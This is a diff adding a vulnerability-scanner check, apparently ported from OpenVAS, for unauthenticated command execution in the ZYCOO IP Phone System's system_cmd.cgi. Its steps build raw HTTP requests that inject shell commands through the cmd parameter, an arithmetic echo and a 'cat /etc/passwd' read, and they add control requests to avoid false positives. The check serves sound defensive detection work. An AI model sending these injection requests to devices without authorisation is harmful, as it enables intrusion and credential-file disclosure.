@@ -1,0 +1,148 @@
+# ZYCOO IP Phone System — command execution in /cgi-bin/system_cmd.cgi (no CVE)
+#
+# system_cmd.cgi runs the value of its cmd parameter in a shell without authentication.
+#
+# Detection (QoD 97, category rce): GET /cgi-bin/system_cmd.cgi?cmd='echo $((A*B))' for two
+# random numbers; the reply must contain the product A*B, which only a shell that evaluates the
+# arithmetic prints (the request carries the expression, never the product). Control: the same
+# request against an absent script must not return the product (an echo/honeypot server is not reported).
+# Fallback (QoD 75): cmd='cat /etc/passwd' returns a passwd entry (root:...:0:0), again with the
+# absent-script control. Only an echo or a read of /etc/passwd is run; nothing is written.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_zycoo_ip_phone_system_rce_vuln.nasl (GPL-2.0-only).
+# Improvement: computed-marker proof first, and an absent-script control request.
+uid: 6af1e374-113d-47c7-be72-5c609b5c3487
+name: "ZYCOO IP Phone System system_cmd.cgi command execution"
+description: |
+  The /cgi-bin/system_cmd.cgi script of the ZYCOO IP Phone System runs the value of its
+  cmd parameter in a shell without requiring authentication, so a remote attacker can run commands.
+
+  The test requests the script with a command that makes the shell print the product of two random
+  numbers and reports the device when the reply contains that product, which only command execution
+  can produce. If that gives nothing it requests cat /etc/passwd and looks for a root entry. The same
+  request against a script name that does not exist is sent as a control. Nothing is written or changed
+  on the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.25
+tags: [zycoo, ip-phone, command-injection, rce]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      let th = target_host;
+      let q = "?cmd='echo%20$((" + a.to_string() + "*" + b.to_string() + "))'";
+      let qp = "?cmd='cat%20/etc/passwd'";
+      let post = " HTTP/1.0\r\nHost: " + th + "\r\n\r\n";
+      #{ prod: (a * b).to_string(),
+         probe: "GET /cgi-bin/system_cmd.cgi" + q + post,
+         ctl: "GET /cgi-bin/noctis-absent-" + rand_hex(4) + ".cgi" + q + post,
+         ppass: "GET /cgi-bin/system_cmd.cgi" + qp + post,
+         cpass: "GET /cgi-bin/noctis-absent-" + rand_hex(4) + ".cgi" + qp + post }
+    store_as: g
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: init-pp
+    action: set_var
+    var_name: pp
+    var_value: {connected: false, banner: ""}
+
+  - id: init-cp
+    action: set_var
+    var_name: cp
+    var_value: {connected: false, banner: ""}
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{g.probe}}"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{g.ctl}}"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(g.prod)"
+    timeout_secs: 10
+    store_as: c
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{g.ppass}}"
+    condition: "p.connected == true && !(type_of(p.banner) == \"string\" && p.banner.contains(g.prod))"
+    timeout_secs: 10
+    store_as: pp
+
+  - id: control-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "{{g.cpass}}"
+    condition: "pp.connected == true && type_of(pp.banner) == \"string\" && egrep(\"root:[^:]*:0:0\", pp.banner) != \"\""
+    timeout_secs: 10
+    store_as: cp
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let ppb = if type_of(pp.banner) == "string" { pp.banner } else { "" };
+      let cpb = if type_of(cp.banner) == "string" { cp.banner } else { "" };
+      let re = "(^|[^0-9])" + g.prod + "([^0-9]|$)";
+      let pre = "root:[^:]*:0:0";
+      let out = "";
+      if pb.starts_with("HTTP/1.") && egrep(re, pb) != "" && c.connected == true && egrep(re, cb) == "" {
+        out = "calc";
+      } else if ppb.starts_with("HTTP/1.") && egrep(pre, ppb) != "" && cp.connected == true && egrep(pre, cpb) == "" {
+        out = "passwd";
+      }
+      #{ hit: out }
+    store_as: res
+
+  - id: report-calc
+    action: match
+    source: res.hit
+    pattern: "^calc$"
+    condition: "res.hit == \"calc\""
+    on_match:
+      finding:
+        title: "ZYCOO IP Phone System system_cmd.cgi command execution"
+        description: "GET /cgi-bin/system_cmd.cgi returned the product of two random numbers computed by a shell expression in the cmd parameter, while the same request against an absent script did not."
+        remediation: "Remove or restrict /cgi-bin/system_cmd.cgi, update the firmware and do not expose the web interface to untrusted networks."
+        confidence_delta: 0.70
+        qod: 97
+        evidence: "The shell expression in the cmd parameter was evaluated and its result {{g.prod}} returned"
+      stop: true
+
+  - id: report-passwd
+    action: match
+    source: res.hit
+    pattern: "^passwd$"
+    condition: "res.hit == \"passwd\""
+    on_match:
+      finding:
+        title: "ZYCOO IP Phone System system_cmd.cgi command execution"
+        description: "GET /cgi-bin/system_cmd.cgi?cmd='cat /etc/passwd' returned a root passwd entry, while the same request against an absent script did not."
+        remediation: "Remove or restrict /cgi-bin/system_cmd.cgi, update the firmware and do not expose the web interface to untrusted networks."
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "cmd='cat /etc/passwd' returned a root:x:0:0 entry"
+      stop: true
